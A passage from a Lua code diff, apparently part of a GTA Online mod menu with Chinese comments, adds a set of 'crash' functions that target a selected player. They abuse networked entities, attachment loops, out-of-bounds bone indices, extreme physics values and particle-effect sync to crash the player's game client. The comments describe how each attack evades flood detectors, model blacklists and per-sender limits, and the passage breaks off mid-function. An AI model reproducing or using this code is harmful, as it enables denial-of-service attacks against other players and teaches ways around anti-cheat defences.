+        return true, "寄生载具 " .. tostring(#ents) .. " 辆 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
+    end
+
+    ------------------------------------------------------------------ 2. 寄生Ped崩溃
+    -- 抓池子里已渲染的联网 Ped，钉选后全部堆到目标身上 + 布娃娃极值（时长 -1、类型 255、坠落速度 ±3.4e38）。
+    local function crash7Paraped(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("寄生Ped")
+        local used = {}
+        local ents = crash7Grab("Ped", 40, pid, used)
+        if #ents == 0 then return false, "附近无可寄生Ped" end
+        local pinned, moved = 0, 0
+        for i = 1, #ents do
+            local e = ents[i]
+            if crash7Net(e, "ped", pid, true) > 0 then pinned = pinned + 1 end
+            local a = (i / #ents) * 6.28318
+            if crash7Place(e, pos.x + math.cos(a) * 0.3, pos.y + math.sin(a) * 0.3, pos.z) then moved = moved + 1 end
+            pcall(function()
+                PED.SET_PED_TO_RAGDOLL_WITH_FALL(e, 2147483647, 2147483647, 255,
+                    pos.x, pos.y, pos.z, 3.4e38, 3.4e38, -3.4e38, 3.4e38, 0.0, 0.0, 0.0)
+            end)
+            pcall(function() PED.SET_PED_TO_RAGDOLL(e, -1, -1, 255, false, false, false) end)
+            Script.Yield(4)
+        end
+        return true, "寄生Ped " .. tostring(#ents) .. " 个 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
+    end
+
+    ------------------------------------------------------------------ 3. 寄生道具崩溃
+    -- 抓池子里已渲染的联网道具（最多 60 个），钉选后全部压到目标坐标 + 速度/角速度极值。
+    local function crash7Paraobj(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("寄生道具")
+        local used = {}
+        local ents = crash7Grab("Object", 60, pid, used)
+        if #ents == 0 then return false, "附近无可寄生道具" end
+        local pinned, moved = 0, 0
+        for i = 1, #ents do
+            local e = ents[i]
+            if crash7Net(e, "obj", pid, true) > 0 then pinned = pinned + 1 end
+            if crash7Place(e, pos.x, pos.y, pos.z + 0.1) then moved = moved + 1 end
+            pcall(function() ENTITY.SET_ENTITY_VELOCITY(e, 3.4e38, -3.4e38, 3.4e38) end)
+            pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(e, 3.4e38, 3.4e38, -3.4e38) end)
+            Script.Yield(3)
+        end
+        return true, "寄生道具 " .. tostring(#ents) .. " 个 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
+    end
+
+    ------------------------------------------------------------------ 4. 劫持载具崩溃
+    -- 不打自己造的实体，直接打目标屁股底下的载具：抢控制权 + 钉选给目标（目标本来就在车里，
+    -- 对端必须应用这些更新），再把前向速度 / 最高速度 / 引擎与车身血量 / 损伤 / 爆胎 / 脏污
+    -- 全部写成极值，共 80 轮持续 1.6 秒。
+    local function crash7Hijackveh(pid)
+        local pos, tped = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("劫持载具")
+        local veh = 0
+        if type(tped) == "number" and tped ~= 0 then
+            pcall(function() veh = VEHICLE.GET_VEHICLE_PED_IS_IN(tped, false) or 0 end)
+        end
+        if type(veh) ~= "number" or veh == 0 then
+            pcall(function()
+                local lv = GTA.GetLocalVehicle()
+                if lv then veh = GTA.PointerToHandle(lv) or 0 end
+            end)
+        end
+        if type(veh) ~= "number" or veh == 0 then return false, "目标不在载具内" end
+        local netId = crash7Net(veh, "veh", pid, true)
+        local rounds = 0
+        for round = 1, 80 do
+            pcall(function() NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(veh) end)
+            pcall(function() VEHICLE.SET_VEHICLE_FORWARD_SPEED(veh, 3.4e38) end)
+            pcall(function() VEHICLE.SET_VEHICLE_MAX_SPEED(veh, 3.4e38) end)
+            pcall(function() VEHICLE.SET_VEHICLE_ENGINE_HEALTH(veh, -2147483648) end)
+            pcall(function() VEHICLE.SET_VEHICLE_BODY_HEALTH(veh, -2147483648) end)
+            pcall(function() VEHICLE.SET_VEHICLE_DAMAGE(veh, 0.0, 0.0, 0.0, 3.4e38, true) end)
+            pcall(function() VEHICLE.SET_VEHICLE_TYRE_BURST(veh, round % 8, true, 3.4e38) end)
+            pcall(function() VEHICLE.SET_VEHICLE_DIRT_LEVEL(veh, 3.4e38) end)
+            pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(veh, 3.4e38, -3.4e38, 3.4e38) end)
+            rounds = rounds + 1
+            Script.Yield(20)
+        end
+        return true, "劫持载具 netId=" .. tostring(netId) .. " / " .. tostring(rounds) .. " 轮"
+    end
+
+    ------------------------------------------------------------------ 5. 钉选抖动崩溃
+    -- 抓 30 个已存在实体，60 轮把 SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER 开/关来回切：
+    -- 对端克隆由它自己的引擎按这个标记本地创建/销毁，不走收到的创建包，防护无从拦截。
+    local function crash7Pintoggle(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("钉选抖动")
+        local used = {}
+        local list = {}
+        for _, kind in ipairs({ "Vehicle", "Ped", "Object" }) do
+            local got = crash7Grab(kind, 12, pid, used)
+            for i = 1, #got do
+                local k = (kind == "Vehicle" and "veh") or (kind == "Ped" and "ped") or "obj"
+                crash7Net(got[i], k, pid, true)
+                list[#list + 1] = { e = got[i], k = k }
+            end
+        end
+        if #list == 0 then return false, "附近无可钉选实体" end
+        local toggles = 0
+        for round = 1, 60 do
+            local on = (round % 2 == 1)
+            for i = 1, #list do
+                local it = list[i]
+                local netId = crash7NetId(it.e, it.k)
+                if netId > 0 then
+                    pcall(function() NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(netId, pid, on) end)
+                    toggles = toggles + 1
+                end
+            end
+            Script.Yield(30)
+        end
+        return true, "钉选抖动 " .. tostring(toggles) .. " 次 / " .. tostring(#list) .. " 实体"
+    end
+
+    ------------------------------------------------------------------ 6. 钉选池耗尽崩溃
+    -- 生成 140 个合法实体并逐个永久钉选给目标（ALWAYS_EXISTS_FOR_PLAYER=true）：
+    -- 对端必须一直保留这些克隆，池子只进不出，且模型都是常见合法模型。
+    local function crash7Pinpool(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("钉选池耗尽")
+        local made, pinned = 0, 0
+        for i = 1, 140 do
+            local kind = (i % 2 == 0) and "obj" or "veh"
+            local hash = (kind == "veh") and CRASH7_VEH[((i - 1) % #CRASH7_VEH) + 1] or CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1]
+            local h = crash7Spawn(kind, hash,
+                pos.x + (math.random() - 0.5) * 4.0,
+                pos.y + (math.random() - 0.5) * 4.0,
+                pos.z + 0.5, 0.0)
+            if h ~= 0 then
+                made = made + 1
+                if crash7Net(h, kind, pid, true) > 0 then pinned = pinned + 1 end
+                pcall(function() ENTITY.FREEZE_ENTITY_POSITION(h, true) end)
+            end
+            Script.Yield(10)
+        end
+        if made == 0 then return false, "实体生成失败" end
+        return true, "钉选池 " .. tostring(pinned) .. "/" .. tostring(made) .. " 个永久占位"
+    end
+
+    ------------------------------------------------------------------ 7. 附着成环崩溃
+    -- 只造 2 个实体：A 附到 B，B 再附到 A，60 轮来回重挂：父子指针成环，
+    -- 对端每帧算世界变换时沿父链无限递归（栈溢出），实体数量只有 2 个，数量型防护看不到。
+    local function crash7Attachloop(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("附着成环")
+        local a = crash7Spawn("obj", CRASH7_OBJ[1], pos.x, pos.y, pos.z + 1.0, 0.0)
+        local b = crash7Spawn("obj", CRASH7_OBJ[2], pos.x + 0.5, pos.y, pos.z + 1.0, 0.0)
+        if a == 0 or b == 0 then return false, "实体生成失败" end
+        crash7Net(a, "obj", pid, true)
+        crash7Net(b, "obj", pid, true)
+        local rounds = 0
+        for round = 1, 60 do
+            pcall(function()
+                ENTITY.ATTACH_ENTITY_TO_ENTITY(a, b, 0, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+            end)
+            pcall(function()
+                ENTITY.ATTACH_ENTITY_TO_ENTITY(b, a, 0, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+            end)
+            rounds = rounds + 1
+            Script.Yield(10)
+        end
+        return true, "附着成环 " .. tostring(rounds) .. " 轮 / 2 实体"
+    end
+
+    ------------------------------------------------------------------ 8. 附着深链崩溃
+    -- 60 层链式附着（第 N 个挂到第 N-1 个身上），再把链尾挂回链头形成闭环：
+    -- 对端求世界变换要沿父链递归 60 层且成环，深度 + 环双重压力，实体只有 60 个。
+    local function crash7Attachdeep(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("附着深链")
+        local chain = {}
+        for i = 1, 60 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 1.0, 0.0)
+            if h ~= 0 then chain[#chain + 1] = h end
+            if i % 8 == 0 then Script.Yield(2) end
+        end
+        if #chain < 2 then return false, "实体生成失败" end
+        crash7Net(chain[1], "obj", pid, true)
+        local links = 0
+        for i = 2, #chain do
+            crash7Net(chain[i], "obj", pid, true)
+            pcall(function()
+                ENTITY.ATTACH_ENTITY_TO_ENTITY(chain[i], chain[i - 1], 0, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+            end)
+            links = links + 1
+        end
+        for round = 1, 30 do
+            pcall(function()
+                ENTITY.ATTACH_ENTITY_TO_ENTITY(chain[#chain], chain[1], 0, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+            end)
+            Script.Yield(10)
+        end
+        return true, "附着深链 " .. tostring(links) .. " 层 / " .. tostring(#chain) .. " 实体"
+    end
+
+    ------------------------------------------------------------------ 9. 附着扇出崩溃
+    -- 1 个宿主 + 80 个子实体全挂同一宿主的不同骨骼，再把宿主挂到它自己身上：
+    -- 对端每帧要为 80 个子实体各算一次骨骼矩阵，且宿主自附形成自环。
+    local function crash7Attachfan(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("附着扇出")
+        local host = crash7Spawn("obj", CRASH7_OBJ[1], pos.x, pos.y, pos.z + 1.0, 0.0)
+        if host == 0 then return false, "宿主生成失败" end
+        crash7Net(host, "obj", pid, true)
+        local kids = 0
+        for i = 1, 80 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 1.0, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function()
+                    ENTITY.ATTACH_ENTITY_TO_ENTITY(h, host, i % 16, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+                end)
+                kids = kids + 1
+            end
+            if i % 8 == 0 then Script.Yield(2) end
+        end
+        if kids == 0 then return false, "子实体生成失败" end
+        for round = 1, 30 do
+            pcall(function()
+                ENTITY.ATTACH_ENTITY_TO_ENTITY(host, host, round % 32, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+            end)
+            Script.Yield(10)
+        end
+        return true, "附着扇出 " .. tostring(kids) .. " 子实体 / 宿主自附"
+    end
+
+    ------------------------------------------------------------------ 10. 附着目标崩溃
+    -- 48 个实体全部挂到目标 Ped 身上，骨骼下标轮换 0..15 到 127 / 255 / 65535 / 2^31-1：
+    -- 对端解析附着节点时按骨骼下标索引目标骨架矩阵，越界直接读穿。
+    local function crash7Attachped(pid)
+        local pos, tped = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        if type(tped) ~= "number" or tped == 0 then return false, "目标 Ped 无效" end
+        crashShieldOn("附着目标")
+        local bones = { 0, 1, 2, 3, 4, 5, 7, 8, 9, 11, 12, 15, 20, 31, 63, 127, 128, 200, 255, 65535, 2147483647 }
+        local n = 0
+        for i = 1, 48 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 1.0, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                local b = bones[((i - 1) % #bones) + 1]
+                pcall(function()
+                    ENTITY.ATTACH_ENTITY_TO_ENTITY(h, tped, b, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, false, false, false, false, 2, true, false)
+                end)
+                n = n + 1
+            end
+            if i % 6 == 0 then Script.Yield(3) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "附着目标 " .. tostring(n) .. " 个 / 非法骨骼"
+    end
+
+    ------------------------------------------------------------------ 11. 同点堆叠崩溃
+    -- 60 辆载具生成在完全相同的坐标上，碰撞 / 动态 / 重力全部打开且不冻结：
+    -- 对端一帧内要对 60 个互相重叠的刚体求解碰撞，经典物理爆炸，全部用合法模型。
+    local function crash7Coordstack(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("同点堆叠")
+        local n = 0
+        for i = 1, 60 do
+            local h = crash7Spawn("veh", CRASH7_VEH[((i - 1) % #CRASH7_VEH) + 1], pos.x, pos.y, pos.z + 0.2, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "veh", pid, true)
+                pcall(function() ENTITY.SET_ENTITY_COLLISION(h, true, true) end)
+                pcall(function() ENTITY.SET_ENTITY_DYNAMIC(h, true) end)
+                pcall(function() ENTITY.SET_ENTITY_HAS_GRAVITY(h, true) end)
+                pcall(function() ENTITY.FREEZE_ENTITY_POSITION(h, false) end)
+                pcall(function() VEHICLE.SET_VEHICLE_ENGINE_ON(h, true, true, false) end)
+                n = n + 1
+            end
+            if i % 5 == 0 then Script.Yield(2) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "同点堆叠 " .. tostring(n) .. " 辆 / 碰撞物理全开"
+    end
+
+    ------------------------------------------------------------------ 12. 零缩放堆叠崩溃
+    -- 40 个实体把 CEntity 的 Height / Width / Thickness 三个倍率写成 0 / -1 / ±3.4e38 / 1e30：
+    -- 对端按倍率算包围盒与碰撞体，0 与负值会让包围盒退化，极值直接算出 NaN 尺寸。
+    local function crash7Scalezero(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("零缩放堆叠")
+        local vals = { 0.0, -1.0, 3.4e38, -3.4e38, 1e-30, 1e30 }
+        local n, writes = 0, 0
+        for i = 1, 40 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.5, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                local obj = crash7EntObj(h)
+                if obj then
+                    local v = vals[((i - 1) % #vals) + 1]
+                    pcall(function() obj.HeightMultiplier = v end)
+                    pcall(function() obj.WidthMultiplier = v end)
+                    pcall(function() obj.ThicknessMultiplier = v end)
+                    writes = writes + 3
+                end
+                n = n + 1
+            end
+            if i % 5 == 0 then Script.Yield(2) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "零缩放 " .. tostring(n) .. " 个 / " .. tostring(writes) .. " 次写"
+    end
+
+    ------------------------------------------------------------------ 13. 质量叠加崩溃
+    -- 40 个实体用 SET_OBJECT_PHYSICS_PARAMS 把重量 / 阻尼 / 重力 / 浮力 全部写成 ±3.4e38：
+    -- 对端物理积分时 质量→∞ / 重力→∞，速度与位置一步算成 NaN 并传染给邻近刚体。
+    local function crash7Physmass(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("质量叠加")
+        local n = 0
+        for i = 1, 40 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.5, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function()
+                    OBJECT.SET_OBJECT_PHYSICS_PARAMS(h, 3.4e38, 3.4e38, 3.4e38, 3.4e38, 3.4e38,
+                        -3.4e38, 3.4e38, 3.4e38, 3.4e38, 3.4e38, 3.4e38)
+                end)
+                pcall(function() ENTITY.SET_ENTITY_VELOCITY(h, 3.4e38, -3.4e38, 3.4e38) end)
+                pcall(function() ENTITY.SET_ENTITY_DYNAMIC(h, true) end)
+                n = n + 1
+            end
+            if i % 5 == 0 then Script.Yield(2) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "质量叠加 " .. tostring(n) .. " 个"
+    end
+
+    ------------------------------------------------------------------ 14. 角速度叠加崩溃
+    -- 40 个实体速度与角速度全部写成 ±3.4e38：对端刚体每帧按角速度积分四元数，
+    -- 一步就算出 NaN 朝向，NaN 再回灌位置。
+    local function crash7Angwild(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("角速度叠加")
+        local n = 0
+        for i = 1, 40 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.5, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(h, 3.4e38, -3.4e38, 3.4e38) end)
+                pcall(function() ENTITY.SET_ENTITY_VELOCITY(h, -3.4e38, 3.4e38, 3.4e38) end)
+                n = n + 1
+            end
+            if i % 5 == 0 then Script.Yield(2) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "角速度叠加 " .. tostring(n) .. " 个"
+    end
+
+    ------------------------------------------------------------------ 15. 四元数归零崩溃
+    -- 40 个实体朝向四元数写 (0,0,0,0)（非单位四元数）再把欧拉角写 ±3.4e38：
+    -- 对端用四元数旋转矩阵求朝向，零四元数归一化除零 → NaN 朝向，随后再写极值覆盖。
+    local function crash7Quatnull(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("四元数归零")
+        local n = 0
+        for i = 1, 40 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.5, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function() ENTITY.SET_ENTITY_QUATERNION(h, 0.0, 0.0, 0.0, 0.0) end)
+                pcall(function() ENTITY.SET_ENTITY_ROTATION(h, 3.4e38, -3.4e38, 3.4e38, 2, true) end)
+                n = n + 1
+            end
+            if i % 5 == 0 then Script.Yield(2) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "四元数归零 " .. tostring(n) .. " 个"
+    end
+
+    ------------------------------------------------------------------ 16. 慢滴叠加崩溃
+    -- 1 个 / 300ms，持续 48 秒，共 160 个合法实体，全部钉选给目标且永不删除：
+    -- 速率远低于常见洪泛检测阈值（通常按每秒 5~20 个判定），池子只进不出，检测器不报。
+    local function crash7Slowdrip(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("慢滴叠加")
+        local n = 0
+        for i = 1, 160 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.3, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function() ENTITY.FREEZE_ENTITY_POSITION(h, true) end)
+                n = n + 1
+            end
+            Script.Yield(300)
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "慢滴 " .. tostring(n) .. " 个 / 约 48 秒"
+    end
+
+    ------------------------------------------------------------------ 17. 抖动叠加崩溃
+    -- 间隔随机 60~600ms，共 120 个实体：固定窗口统计看到的是低均值，实际累计量与持续时长
+    -- 都够打满池子，按"每秒 N 个"的检测器拿不到稳定信号。
+    local function crash7Jitterstack(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("抖动叠加")
+        local n = 0
+        for i = 1, 120 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1],
+                pos.x + (math.random() - 0.5) * 2.0,
+                pos.y + (math.random() - 0.5) * 2.0,
+                pos.z + 0.3, 0.0)
+            if h ~= 0 then
+                crash7Net(h, "obj", pid, true)
+                pcall(function() ENTITY.FREEZE_ENTITY_POSITION(h, true) end)
+                n = n + 1
+            end
+            Script.Yield(math.random(60, 600))
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "抖动叠加 " .. tostring(n) .. " 个"
+    end
+
+    ------------------------------------------------------------------ 18. 类型轮换叠加崩溃
+    -- 载具 / Ped / 道具 / 世界对象 四种类型轮换，共 96 个：按实体类型分桶计数的防护
+    -- （每类各自有上限）全部被摊薄，四类同时累积。
+    local function crash7Typechurn(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("类型轮换")
+        local kinds = { "veh", "ped", "obj", "world" }
+        local n = 0
+        for i = 1, 96 do
+            local kind = kinds[((i - 1) % #kinds) + 1]
+            local hash
+            if kind == "veh" then
+                hash = CRASH7_VEH[((i - 1) % #CRASH7_VEH) + 1]
+            elseif kind == "ped" then
+                hash = CRASH7_PED[((i - 1) % #CRASH7_PED) + 1]
+            else
+                hash = CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1]
+            end
+            local h = crash7Spawn(kind, hash, pos.x + (math.random() - 0.5) * 2.0, pos.y + (math.random() - 0.5) * 2.0, pos.z + 0.3, 0.0)
+            if h ~= 0 then
+                crash7Net(h, kind, pid, true)
+                n = n + 1
+            end
+            Script.Yield(60)
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "类型轮换 " .. tostring(n) .. " 个 / 4 类"
+    end
+
+    ------------------------------------------------------------------ 19. 合法模型叠加崩溃
+    -- 只用最常见的合法模型（adder / zentorno / police / dinghy / buzzard + 长椅 / 垃圾桶 / 烧烤架），
+    -- 共 100 个并逐个钉选：模型黑名单一个都不命中，全部压力落在数量与钉选上。
+    local function crash7Legitmix(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("合法模型叠加")
+        local n = 0
+        for i = 1, 100 do
+            local kind = (i % 2 == 0) and "veh" or "obj"
+            local hash
+            if kind == "veh" then
+                hash = CRASH7_LEGIT_VEH[((i - 1) % #CRASH7_LEGIT_VEH) + 1]
+            else
+                hash = CRASH7_LEGIT_OBJ[((i - 1) % #CRASH7_LEGIT_OBJ) + 1]
+            end
+            local h = crash7Spawn(kind, hash, pos.x + (math.random() - 0.5) * 3.0, pos.y + (math.random() - 0.5) * 3.0, pos.z + 0.3, 0.0)
+            if h ~= 0 then
+                crash7Net(h, kind, pid, true)
+                n = n + 1
+            end
+            Script.Yield(40)
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "合法模型叠加 " .. tostring(n) .. " 个"
+    end
+
+    ------------------------------------------------------------------ 20. 归属分散崩溃
+    -- 80 个实体每个 GiveControl 给房内不同玩家轮流当主人：对端收到的创建包来源分散到
+    -- 每个玩家名下，按"同一发送者每秒创建数"计数的防护拿不到集中信号。
+    local function crash7Splitowner(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("归属分散")
+        local ids = {}
+        if type(Online) == "table" and type(Online.list) == "table" then
+            for _, p in ipairs(Online.list) do
+                if type(p) == "table" and type(p.id) == "number" then ids[#ids + 1] = p.id end
+            end
+        end
+        if #ids == 0 then ids[1] = pid end
+        local n, given = 0, 0
+        for i = 1, 80 do
+            local h = crash7Spawn("obj", CRASH7_OBJ[((i - 1) % #CRASH7_OBJ) + 1], pos.x, pos.y, pos.z + 0.3, 0.0)
+            if h ~= 0 then
+                n = n + 1
+                local owner = ids[((i - 1) % #ids) + 1]
+                pcall(function() GTA.GiveControl(owner, h) end)
+                pcall(function()
+                    ENTITY.SET_ENTITY_COORDS_NO_OFFSET(h, pos.x, pos.y, pos.z + 0.3, false, false, false)
+                end)
+                given = given + 1
+            end
+            if i % 5 == 0 then Script.Yield(5) end
+        end
+        if n == 0 then return false, "实体生成失败" end
+        return true, "归属分散 " .. tostring(given) .. " 个 / " .. tostring(#ids) .. " 个归属"
+    end
+
+    ------------------------------------------------------------------ 21. PTFX 崩溃
+    -- 走 GTA Online 的 CNetworkPtFXWorldStateData 同步通道：START_NETWORKED_PARTICLE_FX_*
+    -- 把 assetHash / effectHash / entityNetId / scale / 坐标写进脚本世界状态，对端收到后
+    -- 直接在本机创建粒子，不走脚本事件校验。四段叠打：
+    --   A 池耗尽：合法字典 + 合法循环特效大量钉在目标 Ped 上，占满 CParticleFx / 发射器池；
+    --   B 极值毒化：同一通道灌 NaN / Inf / ±3.4e38 缩放 + 1e6 偏移，打粒子更新与渲染矩阵；
+    --   C 非法哈希：合法资产 + 不存在特效名 / 不存在资产 + 合法特效名，打对端哈希解析空指针；
+    --   D 非法骨骼：网络循环特效绑越界骨骼索引，打对端骨骼数组越界。
+    -- 自保：本机每批创建后立即 REMOVE_PARTICLE_FX_IN_RANGE 清掉本地粒子实例（只清本地，
+    -- 脚本世界状态里的同步项继续存在），本机不累积粒子；对自己释放时跳过本地清理。
+    local CRASH_PTFX_LOOP = {
+        { dict = "core", name = "fire_vehicle" },
+        { dict = "core", name = "exp_grd_grenade_smoke" },
+        { dict = "scr_agencyheist", name = "scr_fbi_falling_debris" },
+        { dict = "scr_powerplay", name = "sp_powerplay_beast_appear_trails" },
+        { dict = "scr_oddjobtraffickingair", name = "scr_boat_trails_sp" },
+    }
+    local CRASH_PTFX_ONCE = {
+        { dict = "core", name = "exp_grd_vehicle" },
+        { dict = "scr_rcbarry2", name = "scr_clown_appears" },
+        { dict = "veh_khanjali", name = "muz_xm_khanjali_railgun" },
+        { dict = "weap_sm_bom", name = "muz_sm_bom_cannon" },
+    }
+    local CRASH_PTFX_BONES = { 0, -1, 1, 65535, 999999, 2147483647 }
+
+    local function crash7PtfxAsset(dict)
+        if type(dict) ~= "string" or dict == "" then return false end
+        local ok = pcall(function() STREAMING.REQUEST_NAMED_PTFX_ASSET(dict) end)
+        if not ok then return false end
+        for _ = 1, 40 do
+            local loaded = false
+            pcall(function() loaded = STREAMING.HAS_NAMED_PTFX_ASSET_LOADED(dict) == true end)
+            if loaded then return true end
+            Script.Yield(5)
+        end
+        return false
+    end
+
+    local function crash7PtfxUse(dict)
+        pcall(function() GRAPHICS.USE_PARTICLE_FX_ASSET(dict) end)
+    end
+
+    local function crash7PtfxWipe(pos, radius)
+        pcall(function()
+            GRAPHICS.REMOVE_PARTICLE_FX_IN_RANGE(pos.x, pos.y, pos.z, radius or 8.0)
+        end)
+    end
+
+    local function crash7PtfxLoop(name, ent, ox, oy, oz, scale)
+        local h = 0
+        pcall(function()
+            h = GRAPHICS.START_NETWORKED_PARTICLE_FX_LOOPED_ON_ENTITY(
+                name, ent, ox or 0.0, oy or 0.0, oz or 0.0,
+                0.0, 0.0, 0.0, scale or 1.0,
+                false, false, false, 1.0, 1.0, 1.0, 1.0) or 0
+        end)
+        if type(h) ~= "number" then h = 0 end
+        return h
+    end
+
+    local function crash7PtfxOnce(name, x, y, z, scale)
+        local ok = false
+        pcall(function()
+            ok = GRAPHICS.START_NETWORKED_PARTICLE_FX_NON_LOOPED_AT_COORD(
+                name, x, y, z, 0.0, 0.0, 0.0, scale or 1.0,
+                false, false, false, false) == true
+        end)
+        return ok
+    end
+
+    local function crash7PtfxBone(name, ent, bone, scale)
+        local h = 0
+        pcall(function()
+            h = GRAPHICS.START_NETWORKED_PARTICLE_FX_LOOPED_ON_ENTITY_BONE(
+                name, ent, 0.0, 0.0, 0.0, 0.0, 0.0, 0.0, bone, scale or 1.0,
+                false, false, false, 1.0, 1.0, 1.0, 1.0) or 0
+        end)
+        if type(h) ~= "number" then h = 0 end
+        return h
+    end
+
+    local function crash7Ptfx(pid)
+        local pos, tped = getTargetPos(pid)
+        if not pos or type(tped) ~= "number" or tped == 0 then return false, "目标无效" end
+        local lped = crash7LocalPed()
+        if tped == lped and Crash.selfCast ~= true then return false, "目标为本机" end
+        crashShieldOn("PTFX崩溃")
+
+        local cleanLocal = (Crash.selfCast ~= true)
+        local loadedLoop, loadedOnce = {}, {}
+        for i = 1, #CRASH_PTFX_LOOP do
+            if crash7PtfxAsset(CRASH_PTFX_LOOP[i].dict) then
+                loadedLoop[#loadedLoop + 1] = CRASH_PTFX_LOOP[i]
+            end
+        end
+        for i = 1, #CRASH_PTFX_ONCE do
+            if crash7PtfxAsset(CRASH_PTFX_ONCE[i].dict) then
+                loadedOnce[#loadedOnce + 1] = CRASH_PTFX_ONCE[i]
+            end
+        end
+        local nLoop, nOnce = #loadedLoop, #loadedOnce
+        if nLoop == 0 and nOnce == 0 then return false, "PTFX资源加载失败" end
+
+        local created, wiped = 0, 0
+        local function wipeBatch()
+            if cleanLocal then
+                crash7PtfxWipe(pos, 8.0)
+                wiped = wiped + 1
+            end
+        end
+
+        -- A 池耗尽：循环特效钉在目标 Ped 上，目标本地每份都占 CParticleFx 槽位
+        if nLoop > 0 then
+            for i = 1, 640 do
+                local fx = loadedLoop[((i - 1) % nLoop) + 1]
+                crash7PtfxUse(fx.dict)
+                local a = (i % 12) * 0.5236
+                if crash7PtfxLoop(fx.name, tped,
+                    math.cos(a) * 0.35, math.sin(a) * 0.35, 0.2,
+                    1.0 + (i % 5) * 0.5) ~= 0 then
+                    created = created + 1
+                end
+                if i % 6 == 0 then
+                    wipeBatch()
+                    Script.Yield(5)
+                end
+            end
+        end
+        Script.Yield(30)
+
